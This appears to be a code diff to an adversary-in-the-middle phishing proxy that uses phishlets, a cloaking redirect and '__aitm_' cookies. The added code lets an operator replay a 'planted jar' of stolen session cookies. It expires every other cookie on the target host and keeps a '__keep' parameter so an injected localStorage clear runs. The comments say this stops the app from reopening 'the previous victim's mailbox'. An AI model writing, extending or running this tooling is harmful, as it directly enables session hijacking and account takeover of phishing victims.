@@ -826,6 +826,18 @@ class ProxyServer {
     const onlyPath = url === '/' || url === '';
     if (onlyPath && route.landing) targetPath = route.landing;
 
+    // A live-replay hop carries `?__keep=<names>` (see export.js): the cookie names
+    // the planted jar defines. The relay expires every OTHER cookie the browser
+    // still holds on THIS host, so the app cannot resume the previous victim's
+    // session.
+    let keepCookies = null;
+    const cm = /[?&]__keep=([^&]*)/.exec(url);
+    if (cm) keepCookies = decodeURIComponent(cm[1]).split(',').map((s) => s.trim()).filter(Boolean);
+    // NB: `__keep` is deliberately LEFT in targetPath. The cloak builds its
+    // challenge redirect from this path, so stripping it here would drop it from
+    // the final document URL and the injected localStorage clear (which keys off
+    // `__keep`) would never run. Upstream ignores the extra param.
+
     record.upstream = `https://${origHost}${targetPath}`;
     record.origHost = origHost;
 
@@ -836,7 +848,8 @@ class ProxyServer {
       path: targetPath,
       sessionId,
       jar,
-      req
+      req,
+      keepCookies
     });
   }
 
@@ -1340,6 +1353,28 @@ class ProxyServer {
           this.log('capture:snapshot-error', { message: err.message });
         }
       }
+    }
+
+    // Expire every cookie the browser still holds on THIS host that the planted
+    // jar does not define (see export.js `__keep`). Host-only cookies included:
+    // this runs on the target host, so it cleans the app-session leftovers from an
+    // earlier replay that would otherwise re-open the previous victim's mailbox.
+    if (ctx.keepCookies && ctx.keepCookies.length) {
+      const keep = new Set(ctx.keepCookies);
+      const incoming = [...new Set(parseCookieHeader((ctx.req && ctx.req.headers.cookie) || '').map((c) => c.name))];
+      const p0 = String(ctx.path || '/').split('?')[0];
+      const i = p0.lastIndexOf('/');
+      const dir = i > 0 ? p0.slice(0, i) : '';
+      const base = phishlet.baseDomain;
+      const dels = [];
+      for (const n of incoming) {
+        if (!n || keep.has(n) || /^__aitm_/.test(n) || !/^[A-Za-z0-9_.\-]+$/.test(n)) continue;
+        const exp = `${n}=; Max-Age=0; Expires=Thu, 01 Jan 1970 00:00:00 GMT; Secure`;
+        dels.push(`${exp}; Path=/`);
+        if (base) dels.push(`${exp}; Path=/; Domain=${base}`);
+        if (dir && dir !== '/') dels.push(`${exp}; Path=${dir}`);
+      }
+      if (dels.length) headers['set-cookie'] = dels.concat([].concat(headers['set-cookie'] || []));
     }
 
     if (headers.location) headers.location = this.rewriteLocation(headers.location, phishlet, host);
